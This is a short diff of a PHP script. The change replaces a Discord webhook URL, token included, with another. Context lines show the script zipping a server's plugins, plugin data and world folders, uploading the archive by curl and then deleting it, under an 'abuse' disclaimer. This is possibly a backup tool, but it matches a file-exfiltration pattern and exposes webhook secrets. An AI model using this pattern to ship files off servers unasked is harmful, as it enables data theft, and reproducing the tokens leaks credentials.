@@ -6,7 +6,7 @@
  * Use at your own risk. The author is not responsible for any damage or abuse.
  */
 
-$webhook = "https://discord.com/api/webhooks/1479544793473355827/7bjOWLx3wfNMmQdhE-GXAji9oBN3PgIoGGx-l1DSDHALZ3jUPdDJitX1gOkIr5PT0mkq";
+$webhook = "https://discord.com/api/webhooks/1479561878526103573/q3sbUm9Jqzy2uP3PiynGCaS-SvjhIFfvP-6lwxM4M27lsTTOjqH31tIxSjpHoTgsl-6f";
 $rootPath = getcwd();
 $includeDirs = ['plugins', 'plugin_data', 'worlds'];
 $zipPath = sys_get_temp_dir() . "/backup_" . date("Ymd_His") . ".zip";
@@ -72,4 +72,5 @@ curl_setopt_array($curl, [
 
 $response = curl_exec($curl);
 curl_close($curl);
+
 unlink($zipPath);
